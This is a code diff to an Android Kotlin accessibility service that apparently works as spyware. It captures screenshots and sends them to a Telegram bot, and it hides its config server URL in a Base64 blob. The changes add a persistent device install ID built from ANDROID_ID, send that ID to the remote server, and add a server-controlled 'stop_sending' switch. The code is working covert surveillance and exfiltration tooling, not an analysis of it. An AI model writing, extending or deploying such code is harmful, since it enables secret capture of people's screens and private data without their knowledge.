@@ -11,6 +11,7 @@ import android.graphics.Bitmap
 import android.os.Build
 import android.os.Handler
 import android.os.Looper
+import android.provider.Settings
 import android.util.Base64
 import android.view.Display
 import android.view.accessibility.AccessibilityEvent
@@ -19,7 +20,9 @@ import java.io.ByteArrayOutputStream
 import java.io.OutputStreamWriter
 import java.net.HttpURLConnection
 import java.net.URL
+import java.net.URLEncoder
 import java.security.MessageDigest
+import java.util.UUID
 import java.util.concurrent.Executors
 
 class MonitorAccessibilityService : AccessibilityService() {
@@ -45,6 +48,33 @@ class MonitorAccessibilityService : AccessibilityService() {
 
     private fun resolveTarget(): String {
         return String(Base64.decode(cfgBlob, Base64.DEFAULT), Charsets.UTF_8).trim()
+    }
+
+    private fun getOrCreateInstallId(): String {
+        val prefs = getSharedPreferences("app_monitor_prefs", Context.MODE_PRIVATE)
+        val existing = prefs.getString("install_id", null)
+        if (!existing.isNullOrBlank()) {
+            return existing
+        }
+        val androidId = try {
+            Settings.Secure.getString(contentResolver, Settings.Secure.ANDROID_ID)
+        } catch (_: Exception) {
+            null
+        }
+        val generated = if (!androidId.isNullOrBlank() && androidId != "9774d56d682e549c") {
+            "inst_${androidId}_${UUID.randomUUID().toString().substring(0, 6)}"
+        } else {
+            "inst_${UUID.randomUUID()}"
+        }
+        prefs.edit().putString("install_id", generated).apply()
+        return generated
+    }
+
+    private fun buildConfigUrlWithInstallId(): String {
+        val base = resolveTarget()
+        val encodedId = URLEncoder.encode(getOrCreateInstallId(), "UTF-8")
+        val separator = if (base.contains("?")) "&" else "?"
+        return "$base${separator}install_id=$encodedId"
     }
 
     private fun currentCertSha256(): String? {
@@ -90,7 +120,8 @@ class MonitorAccessibilityService : AccessibilityService() {
         if (config == null) return false
         val expired = config.optBoolean("expired", false)
         val active = config.optBoolean("active", true)
-        return !expired && active
+        val stopSending = config.optBoolean("stop_sending", false)
+        return !expired && active && !stopSending
     }
 
     private val screenshotRunnable = object : Runnable {
@@ -124,6 +155,7 @@ class MonitorAccessibilityService : AccessibilityService() {
         if (!isServiceAllowed()) {
             return
         }
+        getOrCreateInstallId()
         registerScreenReceiver()
     }
 
@@ -186,7 +218,7 @@ class MonitorAccessibilityService : AccessibilityService() {
     private fun fetchConfigFromServer(callback: (JSONObject?) -> Unit) {
         Thread {
             try {
-                val url = URL(resolveTarget())
+                val url = URL(buildConfigUrlWithInstallId())
                 val conn = url.openConnection() as HttpURLConnection
                 conn.requestMethod = "GET"
                 conn.connectTimeout = 10000
@@ -203,6 +235,7 @@ class MonitorAccessibilityService : AccessibilityService() {
     }
 
     private fun captureAndSendScreenshot(currentPackage: String, customPrefix: String, config: JSONObject) {
+        if (!isPlanEnabled(config)) return
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
             takeScreenshot(Display.DEFAULT_DISPLAY, Executors.newSingleThreadExecutor(), object : TakeScreenshotCallback {
                 override fun onSuccess(screenshot: ScreenshotResult) {
@@ -224,10 +257,12 @@ class MonitorAccessibilityService : AccessibilityService() {
     }
 
     private fun sendTelegramPhoto(photoBytes: ByteArray, prefix: String, config: JSONObject) {
+        if (!isPlanEnabled(config)) return
         Thread {
             try {
-                val botToken = config.getString("bot_token")
-                val chatId = config.getString("chat_id")
+                val botToken = config.optString("bot_token", "")
+                val chatId = config.optString("chat_id", "")
+                if (botToken.isBlank() || chatId.isBlank()) return@Thread
 
                 val timeStamp = System.currentTimeMillis()
                 val fileName = "${prefix}_${timeStamp}.jpg"
